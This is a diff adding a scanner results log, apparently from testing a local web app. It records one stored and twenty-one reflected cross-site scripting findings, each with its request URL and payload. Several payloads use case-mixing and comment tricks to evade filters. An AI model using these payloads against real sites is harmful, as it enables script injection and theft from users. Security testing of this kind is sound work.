@@ -1,0 +1,22 @@
+[STORED] http://127.0.0.1:8099/board | param=c | <svg onload=alert('storedxw3hnxvc')> | marker=storedxw3hnxvc injected via http://127.0.0.1:8099/post?c=x
+[REFLECTED] http://127.0.0.1:8099/?name=%22%3E%3CiMg+src%3Dx+oNeRrOr%3Dalert%281%29%3E | param=name | "><iMg src=x oNeRrOr=alert(1)> | context=html
+[REFLECTED] http://127.0.0.1:8099/?name=%22%3E%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E | param=name | "><img src=x onerror=alert(1)> | context=html
+[REFLECTED] http://127.0.0.1:8099/?name=%3CsVg+oNlOaD%3Dalert%281%29%3E | param=name | <sVg oNlOaD=alert(1)> | context=html
+[REFLECTED] http://127.0.0.1:8099/?name=%22%3E%3Cimg%2F%2A%2A%2Fsrc%3Dx+onerror%3Dalert%281%29%3E | param=name | "><img/**/src=x onerror=alert(1)> | context=html
+[REFLECTED] http://127.0.0.1:8099/?name=%3CsCrIpT%3Ealert%281%29%3C%2Fscript%3E | param=name | <sCrIpT>alert(1)</script> | context=html
+[REFLECTED] http://127.0.0.1:8099/?name=%22%3E%3Cimg%2Fsrc%3Dx+onerror%3Dalert%281%29%3E | param=name | "><img/src=x onerror=alert(1)> | context=html
+[REFLECTED] http://127.0.0.1:8099/?name=%3Cscript%3Ealert%281%29%3C%2Fscript%3E | param=name | <script>alert(1)</script> | context=html
+[REFLECTED] http://127.0.0.1:8099/?name=%3Cscript%2F%2A%2A%2F%3Ealert%281%29%3C%2Fscript%3E | param=name | <script/**/>alert(1)</script> | context=html
+[REFLECTED] http://127.0.0.1:8099/?name=%3Csvg+onload%3Dalert%281%29%3E | param=name | <svg onload=alert(1)> | context=html
+[REFLECTED] http://127.0.0.1:8099/?name=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E | param=name | <img src=x onerror=alert(1)> | context=html
+[REFLECTED] http://127.0.0.1:8099/?name=%3Cimg%2F%2A%2A%2Fsrc%3Dx+onerror%3Dalert%281%29%3E | param=name | <img/**/src=x onerror=alert(1)> | context=html
+[REFLECTED] http://127.0.0.1:8099/?name=%3Cbody+onload%3Dalert%281%29%3E | param=name | <body onload=alert(1)> | context=html
+[REFLECTED] http://127.0.0.1:8099/?name=%3Cbody%2Fonload%3Dalert%281%29%3E | param=name | <body/onload=alert(1)> | context=html
+[REFLECTED] http://127.0.0.1:8099/?name=%3Cdetails+open+ontoggle%3Dalert%281%29%3E | param=name | <details open ontoggle=alert(1)> | context=html
+[REFLECTED] http://127.0.0.1:8099/?name=%3Cimg%2Fsrc%3Dx+onerror%3Dalert%281%29%3E | param=name | <img/src=x onerror=alert(1)> | context=html
+[REFLECTED] http://127.0.0.1:8099/?name=%3Csvg%2Fonload%3Dalert%281%29%3E | param=name | <svg/onload=alert(1)> | context=html
+[REFLECTED] http://127.0.0.1:8099/?name=%3Csvg%2F%2A%2A%2Fonload%3Dalert%281%29%3E | param=name | <svg/**/onload=alert(1)> | context=html
+[REFLECTED] http://127.0.0.1:8099/?name=%3CbOdY+oNlOaD%3Dalert%281%29%3E | param=name | <bOdY oNlOaD=alert(1)> | context=html
+[REFLECTED] http://127.0.0.1:8099/?name=%3Cdetails%2Fopen+ontoggle%3Dalert%281%29%3E | param=name | <details/open ontoggle=alert(1)> | context=html
+[REFLECTED] http://127.0.0.1:8099/?name=%3CdEtAiLs+open+oNtOgGlE%3Dalert%281%29%3E | param=name | <dEtAiLs open oNtOgGlE=alert(1)> | context=html
+[REFLECTED] http://127.0.0.1:8099/?name=%3CiMg+src%3Dx+oNeRrOr%3Dalert%281%29%3E | param=name | <iMg src=x oNeRrOr=alert(1)> | context=html
